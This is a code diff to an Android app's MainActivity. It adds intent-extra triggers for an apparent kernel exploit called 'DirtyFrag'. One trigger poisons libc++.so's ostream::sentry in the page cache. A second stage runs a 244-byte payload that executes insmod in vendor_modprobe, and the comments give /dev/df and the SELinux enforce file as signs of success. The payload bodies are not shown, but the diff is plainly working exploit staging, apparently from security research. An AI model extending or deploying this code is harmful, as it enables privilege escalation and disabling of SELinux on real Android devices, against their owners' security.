@@ -278,7 +278,26 @@ class MainActivity : ComponentActivity() {
         //   am start ... --ez dftest true
         if (b.getBoolean("dftest", false)) {
             Thread {
+                DirtyFrag.readable()
                 val r = DirtyFrag.probe(this)
+                runOnUiThread { log(r) }
+            }.start()
+        }
+        // Poison libc++.so's ostream::sentry with a prctl marker.  Page cache
+        // only; a reboot clears it.  See DirtyFrag.hookLibcxx.
+        if (b.getBoolean("dfhook", false)) {
+            Thread {
+                val r = DirtyFrag.hookLibcxx(this)
+                runOnUiThread { log(r) }
+            }.start()
+        }
+        // The real 244-byte payload: executes insmod in vendor_modprobe.
+        //   am start ... --ez dfhook2 true
+        // Only meaningful on a clean boot; the two observables are /dev/df and
+        // /sys/fs/selinux/enforce.  See work/DF-32BIT-AUDIT-2026-11-05.md.
+        if (b.getBoolean("dfhook2", false)) {
+            Thread {
+                val r = DirtyFrag.hookLibcxxStage2(this)
                 runOnUiThread { log(r) }
             }.start()
         }
